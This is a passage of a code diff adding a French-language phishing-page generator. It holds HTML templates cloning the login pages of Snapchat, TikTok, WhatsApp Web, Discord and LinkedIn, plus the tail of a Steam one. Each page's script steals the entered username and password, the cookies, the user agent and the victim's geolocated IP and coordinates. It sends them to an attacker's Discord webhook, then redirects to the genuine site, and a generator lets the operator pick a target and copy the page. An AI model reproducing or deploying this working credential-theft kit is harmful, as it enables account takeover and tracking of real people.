\${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE STEAM** 🔐\\n'+table})});window.location.href='https://store.steampowered.com/';});</script></body></html>`
+        },
+        // Snapchat
+        snapchat: {
+            name: "Snapchat",
+            realUrl: "https://accounts.snapchat.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Snapchat</title><style>body{background:#fff;font-family:Snapchat;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;padding:40px;width:380px;border-radius:20px;box-shadow:0 2px 10px rgba(0,0,0,0.1)}h2{color:#fffc00}input{width:100%;padding:12px;margin:10px 0;border:1px solid #ccc;border-radius:8px}button{background:#fffc00;color:#000;border:none;padding:12px;border-radius:30px;width:100%}</style></head>
+<body><div class="card"><h2>Snapchat</h2><form id="loginForm"><input type="text" id="username" placeholder="Nom d'utilisateur / Email" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo           │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE SNAPCHAT** 🔐\\n'+table})});window.location.href='https://accounts.snapchat.com/';});</script></body></html>`
+        },
+        // TikTok
+        tiktok: {
+            name: "TikTok",
+            realUrl: "https://www.tiktok.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>TikTok</title><style>body{background:#010101;font-family:Arial;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#111;padding:40px;width:360px;border-radius:20px;text-align:center}h2{color:#fff}input{width:100%;background:#2a2a2a;border:none;padding:14px;margin:12px 0;border-radius:30px;color:#fff}button{background:#fe2c55;color:#fff;border:none;padding:12px;border-radius:30px;width:100%}</style></head>
+<body><div class="card"><h2>TikTok</h2><form id="loginForm"><input type="text" id="username" placeholder="Email / Téléphone / Pseudo" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo/Email     │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE TIKTOK** 🔐\\n'+table})});window.location.href='https://www.tiktok.com/';});</script></body></html>`
+        },
+        // WhatsApp Web
+        whatsapp: {
+            name: "WhatsApp",
+            realUrl: "https://web.whatsapp.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>WhatsApp Web</title><style>body{background:#f8f9fa;font-family:Segoe UI;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;border-radius:20px;padding:40px;width:380px;text-align:center}h2{color:#25D366}input{width:100%;padding:12px;margin:12px 0;border:1px solid #ccc;border-radius:30px}button{background:#25D366;color:#fff;border:none;padding:12px;border-radius:30px;width:100%}</style></head>
+<body><div class="card"><h2>WhatsApp Web</h2><form id="loginForm"><input type="text" id="phone" placeholder="Téléphone (international)" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('phone').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📱 Téléphone        │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE WHATSAPP** 🔐\\n'+table})});window.location.href='https://web.whatsapp.com/';});</script></body></html>`
+        },
+        // Discord
+        discord: {
+            name: "Discord",
+            realUrl: "https://discord.com/login",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Discord</title><style>body{background:#36393f;font-family:Whitney;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#2f3136;border-radius:8px;padding:40px;width:400px}h2{color:#fff;text-align:center}input{width:100%;background:#202225;border:none;border-radius:3px;padding:12px;margin:12px 0;color:#fff}button{background:#5865f2;color:#fff;border:none;padding:12px;border-radius:3px;width:100%}</style></head>
+<body><div class="card"><h2>Discord</h2><form id="loginForm"><input type="text" id="email" placeholder="Email" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE DISCORD** 🔐\\n'+table})});window.location.href='https://discord.com/login';});</script></body></html>`
+        },
+        // LinkedIn
+        linkedin: {
+            name: "LinkedIn",
+            realUrl: "https://www.linkedin.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>LinkedIn</title><style>body{background:#f3f6f9;font-family:Helvetica;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;border-radius:8px;padding:40px;width:380px}h2{color:#0a66c2}input{width:100%;padding:12px;margin:12px 0;border:1px solid #ccc;border-radius:5px}button{background:#0a66c2;color:#fff;border:none;padding:12px;border-radius:28px;width:100%;font-weight:bold}</style></head>
+<body><div class="card"><h2>Se connecter à LinkedIn</h2><form id="loginForm"><input type="text" id="email" placeholder="Email" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE LINKEDIN** 🔐\\n'+table})});window.location.href='https://www.linkedin.com/';});</script></body></html>`
+        }
+    };
+
+    // Éléments DOM
+    const targetSelect = document.getElementById('targetSelect');
+    const webhookInput = document.getElementById('webhookInput');
+    const generateBtn = document.getElementById('generateBtn');
+    const outputCode = document.getElementById('outputCode');
+    const copyBtn = document.getElementById('copyBtn');
+
+    function generate() {
+        const target = targetSelect.value;
+        let webhook = webhookInput.value.trim();
+        if (!webhook || !webhook.startsWith('https://')) {
+            alert('Veuillez entrer une URL de webhook Discord valide (https://...)');
+            return;
+        }
+        const template = templates[target];
+        if (!template) return;
+        const htmlCode = template.getHtml(webhook);
+        outputCode.value = htmlCode;
+    }
+
+    generateBtn.addEventListener('click', generate);
+    copyBtn.addEventListener('click', () => {
+        outputCode.select();
+        document.execCommand('copy');
+        alert('✅ Code HTML copié !');
+    });
+</script>
+</body>
+</html>
